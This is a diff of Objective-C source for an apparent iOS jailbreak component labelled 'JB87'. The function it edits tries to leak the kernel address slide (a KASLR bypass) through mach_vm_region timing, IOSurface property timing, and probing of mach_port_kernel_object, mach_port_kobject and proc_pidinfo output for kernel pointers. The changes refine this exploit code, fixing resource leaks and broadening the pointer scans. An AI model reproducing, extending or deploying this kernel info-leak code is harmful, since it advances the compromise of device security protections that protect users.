@@ -55236,10 +55236,13 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
         // =====================================================================
         // VECTOR A: Statistical timing validation — 10 rounds × 256 slides
         // =====================================================================
-        log(@"JB87: === Vector A: Statistical timing (10 rounds × 256 slides × 100 reps) ===");
+        log(@"JB87: === Vector A: Statistical timing (3 rounds × 128 slides × 30 reps) ===");
 
         typedef int (*fn_mv_region)(unsigned int, uint64_t *, uint64_t *, int, void *, unsigned int *, unsigned int *);
         fn_mv_region sym_mvr = (fn_mv_region)dlsym(RTLD_DEFAULT, "mach_vm_region");
+
+        typedef int (*fn_pdealloc_a)(unsigned int, unsigned int);
+        fn_pdealloc_a sym_pdealloc_a = (fn_pdealloc_a)dlsym(RTLD_DEFAULT, "mach_port_deallocate");
 
         int pA_consistent = 0;
         uint64_t pA_best_slide = 0;
@@ -55273,7 +55276,10 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
                         memset(info, 0, 256);
                         unsigned int cnt = 256 / 4;
                         unsigned int obj_name = 0;
-                        sym_mvr(task, &addr, &sz, 2, info, &cnt, &obj_name);
+                        int rkr = sym_mvr(task, &addr, &sz, 2, info, &cnt, &obj_name);
+                        if (rkr == 0 && obj_name != 0 && sym_pdealloc_a) {
+                            sym_pdealloc_a(task, obj_name);
+                        }
                     }
                     uint64_t elapsed = sym_abs() - t0;
                     round_times[i] = elapsed;
@@ -55362,51 +55368,20 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
         log(@"JB87: === Vector B: IOSurface kernel-side timing ===");
         int pB_anomalies = 0;
 
-        typedef void *(*fn_iosc)(void *);
-        typedef void (*fn_iossv)(void *, void *, void *);
-        typedef void *(*fn_ioscv)(void *, void *);
-        typedef uint32_t (*fn_iosid)(void *);
-        fn_iosc sym_create = (fn_iosc)dlsym(RTLD_DEFAULT, "IOSurfaceCreate");
-        fn_iossv sym_setval = (fn_iossv)dlsym(RTLD_DEFAULT, "IOSurfaceSetValue");
-        fn_ioscv sym_copyval = (fn_ioscv)dlsym(RTLD_DEFAULT, "IOSurfaceCopyValue");
-        fn_iosid sym_getid = (fn_iosid)dlsym(RTLD_DEFAULT, "IOSurfaceGetID");
+        ISRSymbols symB;
+        BOOL symB_ok = isr_load(&symB);
 
-        typedef void *(*fn_cfnum)(void *, int, const void *);
-        typedef void *(*fn_cfstr)(const char *);
-        typedef void *(*fn_cfdata)(void *, const uint8_t *, long);
-        typedef void (*fn_cfrel)(void *);
-        fn_cfnum sym_cfnum = (fn_cfnum)dlsym(RTLD_DEFAULT, "CFNumberCreate");
-        fn_cfstr sym_cfstr = (fn_cfstr)dlsym(RTLD_DEFAULT, "CFStringCreateWithCString");
-        fn_cfdata sym_cfdata = (fn_cfdata)dlsym(RTLD_DEFAULT, "CFDataCreate");
-        fn_cfrel sym_cfrel = (fn_cfrel)dlsym(RTLD_DEFAULT, "CFRelease");
+        typedef void (*fn_iossv)(IOSurfaceRef, CFStringRef, CFTypeRef);
+        typedef CFTypeRef (*fn_ioscv)(IOSurfaceRef, CFStringRef);
+        fn_iossv sym_setval = symB_ok ? (fn_iossv)dlsym(symB.iosurface, "IOSurfaceSetValue") : NULL;
+        fn_ioscv sym_copyval = symB_ok ? (fn_ioscv)dlsym(symB.iosurface, "IOSurfaceCopyValue") : NULL;
 
-        typedef void *(*fn_cfdict_create)(void *, const void **, const void **, long, void *, void *);
-        fn_cfdict_create sym_dictcr = (fn_cfdict_create)dlsym(RTLD_DEFAULT, "CFDictionaryCreateMutable");
-        typedef void (*fn_cfdict_set)(void *, const void *, const void *);
-        fn_cfdict_set sym_dictset = (fn_cfdict_set)dlsym(RTLD_DEFAULT, "CFDictionarySetValue");
-
-        if (sym_create && sym_setval && sym_copyval && sym_getid && sym_abs &&
-            sym_cfnum && sym_cfstr && sym_cfdata && sym_cfrel && sym_dictcr && sym_dictset && !isr_stopped()) {
-
-            void *dict = sym_dictcr(NULL, NULL, NULL, 0, NULL, NULL);
-            int w = 32; int h = 32; int bpe = 4; int pf = 0x42475241;
-            void *kW = sym_cfstr("IOSurfaceWidth");
-            void *kH = sym_cfstr("IOSurfaceHeight");
-            void *kB = sym_cfstr("IOSurfaceBytesPerElement");
-            void *kP = sym_cfstr("IOSurfacePixelFormat");
-            void *vW = sym_cfnum(NULL, 3, &w);
-            void *vH = sym_cfnum(NULL, 3, &h);
-            void *vB = sym_cfnum(NULL, 3, &bpe);
-            void *vP = sym_cfnum(NULL, 3, &pf);
-            sym_dictset(dict, kW, vW); sym_dictset(dict, kH, vH);
-            sym_dictset(dict, kB, vB); sym_dictset(dict, kP, vP);
-
-            void *surface = sym_create(dict);
-            sym_cfrel(dict); sym_cfrel(kW); sym_cfrel(kH); sym_cfrel(kB); sym_cfrel(kP);
-            sym_cfrel(vW); sym_cfrel(vH); sym_cfrel(vB); sym_cfrel(vP);
+        if (symB_ok && sym_setval && sym_copyval && !isr_stopped()) {
+            NSDictionary *paramsB = isr_default_surface_params(32, 32);
+            IOSurfaceRef surface = symB.create((__bridge CFDictionaryRef)paramsB);
 
             if (surface) {
-                uint32_t sid = sym_getid(surface);
+                uint32_t sid = symB.getID(surface);
                 log([NSString stringWithFormat:@"JB87-B: IOSurface created ID=%u", sid]);
 
                 int num_sizes = 12;
@@ -55417,31 +55392,30 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
                 uint64_t *get_times = (uint64_t *)calloc((size_t)num_sizes, sizeof(uint64_t));
 
                 for (int s = 0; s < num_sizes && !isr_stopped(); s++) {
-                    int sz = sizes[s];
-                    uint8_t *buf = (uint8_t *)calloc(1, (size_t)sz);
-                    for (int b = 0; b < sz; b++) buf[b] = (uint8_t)(b & 0xFF);
-                    void *data = sym_cfdata(NULL, buf, (long)sz);
+                    @autoreleasepool {
+                        int sz = sizes[s];
+                        NSMutableData *mdata = [NSMutableData dataWithLength:(NSUInteger)sz];
+                        uint8_t *mbytes = (uint8_t *)[mdata mutableBytes];
+                        for (int b = 0; b < sz; b++) mbytes[b] = (uint8_t)(b & 0xFF);
 
-                    char keyname[64];
-                    snprintf(keyname, sizeof(keyname), "jb87_prop_%d", sz);
-                    void *key = sym_cfstr(keyname);
+                        NSString *keyStr = [NSString stringWithFormat:@"jb87_prop_%d", sz];
+                        CFStringRef key = (__bridge CFStringRef)keyStr;
+                        CFDataRef data = (__bridge CFDataRef)mdata;
 
-                    uint64_t t0 = sym_abs();
-                    for (int r = 0; r < timing_reps; r++) {
-                        sym_setval(surface, key, data);
+                        uint64_t t0 = sym_abs();
+                        for (int r = 0; r < timing_reps; r++) {
+                            sym_setval(surface, key, data);
+                        }
+                        set_times[s] = sym_abs() - t0;
+
+                        uint64_t t1 = sym_abs();
+                        for (int r = 0; r < timing_reps; r++) {
+                            CFTypeRef val = sym_copyval(surface, key);
+                            if (val) CFRelease(val);
+                        }
+                        get_times[s] = sym_abs() - t1;
                     }
-                    set_times[s] = sym_abs() - t0;
-
-                    uint64_t t1 = sym_abs();
-                    for (int r = 0; r < timing_reps; r++) {
-                        void *val = sym_copyval(surface, key);
-                        if (val) sym_cfrel(val);
-                    }
-                    get_times[s] = sym_abs() - t1;
-
-                    sym_cfrel(key);
-                    sym_cfrel(data);
-                    free(buf);
+                    usleep(200);
                 }
 
                 log(@"JB87-B: Property timing results (size → set/get ticks):");
@@ -55473,12 +55447,14 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
 
                 free(set_times);
                 free(get_times);
+                CFRelease(surface);
             } else {
                 log(@"JB87-B: IOSurfaceCreate returned NULL");
             }
         } else {
-            log(@"JB87-B: Missing IOSurface or CF symbols");
+            log(@"JB87-B: Missing IOSurface symbols");
         }
+        if (symB_ok) isr_unload(&symB);
 
         results[@"vecB_anomalies"] = @(pB_anomalies);
         log([NSString stringWithFormat:@"JB87-B: Done. anomalies=%d", pB_anomalies]);
@@ -55593,36 +55569,26 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
                 }
             }
 
-            typedef int (*fn_pktask)(unsigned int, unsigned int, void *, unsigned int *);
+            log(@"JB87-C: step=kobject");
+
+            typedef int (*fn_pktask)(unsigned int, unsigned int, unsigned int *, unsigned int *);
             fn_pktask sym_pk = (fn_pktask)dlsym(RTLD_DEFAULT, "mach_port_kernel_object");
             if (sym_pk && !isr_stopped()) {
                 unsigned int kobj_type = 0;
                 unsigned int kobj_addr = 0;
-                uint8_t kobj_buf[16];
-                memset(kobj_buf, 0, 16);
-                unsigned int *kobj_data = (unsigned int *)kobj_buf;
-                int kr = sym_pk(task, task, kobj_data, &kobj_type);
-                uint64_t addr64 = (uint64_t)kobj_data[0] | ((uint64_t)kobj_data[1] << 32);
-                log([NSString stringWithFormat:@"JB87-C: port_kernel_object(task): kr=%d type=%u addr=0x%llx", kr, kobj_type, addr64]);
-                if (addr64 != 0 && ((addr64 >> 40) == 0xFFFFFE || (addr64 >> 40) == 0xFFFFFF)) {
-                    pC_signals++;
-                    total_signals++;
-                    best_slide = addr64 - 0xFFFFFE0007004000ULL;
-                    log([NSString stringWithFormat:@"JB87-C: KPTR from port_kernel_object! 0x%llx", addr64]);
-                }
+                int kr = sym_pk(task, task, &kobj_type, &kobj_addr);
+                log([NSString stringWithFormat:@"JB87-C: port_kernel_object(task): kr=%d type=%u addr=0x%x", kr, kobj_type, kobj_addr]);
 
                 unsigned int host_port = sym_hself();
-                memset(kobj_buf, 0, 16);
-                kr = sym_pk(task, host_port, kobj_data, &kobj_type);
-                addr64 = (uint64_t)kobj_data[0] | ((uint64_t)kobj_data[1] << 32);
-                log([NSString stringWithFormat:@"JB87-C: port_kernel_object(host): kr=%d type=%u addr=0x%llx", kr, kobj_type, addr64]);
-                if (addr64 != 0 && ((addr64 >> 40) == 0xFFFFFE || (addr64 >> 40) == 0xFFFFFF)) {
-                    pC_signals++;
-                    total_signals++;
-                    if (!best_slide) best_slide = addr64 - 0xFFFFFE0007004000ULL;
-                    log([NSString stringWithFormat:@"JB87-C: KPTR from port_kernel_object(host)! 0x%llx", addr64]);
-                }
+                kobj_type = 0;
+                kobj_addr = 0;
+                kr = sym_pk(task, host_port, &kobj_type, &kobj_addr);
+                log([NSString stringWithFormat:@"JB87-C: port_kernel_object(host): kr=%d type=%u addr=0x%x", kr, kobj_type, kobj_addr]);
+            } else {
+                log(@"JB87-C: mach_port_kernel_object not available");
             }
+
+            log(@"JB87-C: step=kobject64");
 
             typedef int (*fn_pktask64)(unsigned int, unsigned int, unsigned int *, uint64_t *);
             fn_pktask64 sym_pk64 = (fn_pktask64)dlsym(RTLD_DEFAULT, "mach_port_kobject");
@@ -55637,65 +55603,41 @@ void iosurface_kaslr_definitive(ISRLogBlock _Nonnull log, ISRDoneBlock _Nonnull 
                     if (!best_slide) best_slide = kaddr64 - 0xFFFFFE0007004000ULL;
                     log([NSString stringWithFormat:@"JB87-C: KPTR from mach_port_kobject! 0x%llx", kaddr64]);
                 }
+            } else {
+                log(@"JB87-C: mach_port_kobject not available");
             }
 
-            typedef int (*fn_proc_info)(int, int, uint64_t, void *, int);
-            fn_proc_info sym_pinfo = (fn_proc_info)dlsym(RTLD_DEFAULT, "proc_info");
-            if (!sym_pinfo) sym_pinfo = (fn_proc_info)dlsym(RTLD_DEFAULT, "__proc_info");
+            log(@"JB87-C: step=proc_pidinfo");
+
+            typedef int (*fn_proc_pidinfo)(int, int, uint32_t, uint64_t, void *, int);
+            fn_proc_pidinfo sym_pinfo = (fn_proc_pidinfo)dlsym(RTLD_DEFAULT, "proc_pidinfo");
             if (sym_pinfo && !isr_stopped()) {
-                uint8_t pibuf[1024];
-                memset(pibuf, 0, 1024);
                 int pid = (int)getpid();
-                int ret = sym_pinfo(2, pid, 0, pibuf, 1024);
-                log([NSString stringWithFormat:@"JB87-C: proc_info(PROC_PIDTASKINFO) ret=%d", ret]);
-                if (ret > 0) {
+                uint8_t pibuf[512];
+
+                for (int flav = 1; flav <= 20 && !isr_stopped(); flav++) {
+                    memset(pibuf, 0, sizeof(pibuf));
+                    int ret = sym_pinfo(pid, flav, 0, 0, pibuf, (int)sizeof(pibuf));
+                    if (ret <= 0) continue;
+
+                    int found = 0;
                     uint64_t *words = (uint64_t *)pibuf;
                     int nw = ret / 8;
-                    for (int w = 0; w < nw && w < 128; w++) {
-                        if ((words[w] >> 40) == 0xFFFFFE || (words[w] >> 40) == 0xFFFFFF) {
+                    if (nw > (int)(sizeof(pibuf) / 8)) nw = (int)(sizeof(pibuf) / 8);
+                    for (int w = 0; w < nw; w++) {
+                        uint64_t val = words[w];
+                        if ((val >> 40) == 0xFFFFFE || (val >> 40) == 0xFFFFFF) {
+                            found++;
                             pC_signals++;
                             total_signals++;
-                            if (!best_slide) best_slide = words[w] - 0xFFFFFE0007004000ULL;
-                            log([NSString stringWithFormat:@"JB87-C: KPTR from proc_info[%d]=0x%llx", w, words[w]]);
+                            if (!best_slide) best_slide = val - 0xFFFFFE0007004000ULL;
+                            log([NSString stringWithFormat:@"JB87-C: KPTR proc_pidinfo flav=%d[%d]=0x%llx", flav, w, val]);
                         }
                     }
-                }
-
-                memset(pibuf, 0, 1024);
-                ret = sym_pinfo(2, pid, 1, pibuf, 1024);
-                log([NSString stringWithFormat:@"JB87-C: proc_info(flavor=1) ret=%d", ret]);
-                if (ret > 0) {
-                    uint64_t *words = (uint64_t *)pibuf;
-                    int nw = ret / 8;
-                    for (int w = 0; w < nw && w < 128; w++) {
-                        if ((words[w] >> 40) == 0xFFFFFE || (words[w] >> 40) == 0xFFFFFF) {
-                            pC_signals++;
-                            total_signals++;
-                            if (!best_slide) best_slide = words[w] - 0xFFFFFE0007004000ULL;
-                            log([NSString stringWithFormat:@"JB87-C: KPTR from proc_info_f1[%d]=0x%llx", w, words[w]]);
-                        }
-                    }
-                }
-
-                for (int flav = 3; flav <= 20 && !isr_stopped(); flav++) {
-                    memset(pibuf, 0, 1024);
-                    ret = sym_pinfo(2, pid, flav, pibuf, 1024);
-                    if (ret > 0) {
-                        uint64_t *words = (uint64_t *)pibuf;
-                        int nw = ret / 8;
-                        for (int w = 0; w < nw && w < 128; w++) {
-                            if ((words[w] >> 40) == 0xFFFFFE || (words[w] >> 40) == 0xFFFFFF) {
-                                pC_signals++;
-                                total_signals++;
-                                if (!best_slide) best_slide = words[w] - 0xFFFFFE0007004000ULL;
-                                log([NSString stringWithFormat:@"JB87-C: KPTR proc_info flav=%d[%d]=0x%llx", flav, w, words[w]]);
-                            }
-                        }
-                        log([NSString stringWithFormat:@"JB87-C: proc_info(flav=%d) ret=%d kptrs=%d", flav, ret, 0]);
-                    }
+                    log([NSString stringWithFormat:@"JB87-C: proc_pidinfo flav=%d ret=%d kptrs=%d", flav, ret, found]);
                 }
             } else {
-                log(@"JB87-C: proc_info not found");
+                log(@"JB87-C: proc_pidinfo not available");
             }
 
             free(task_times);
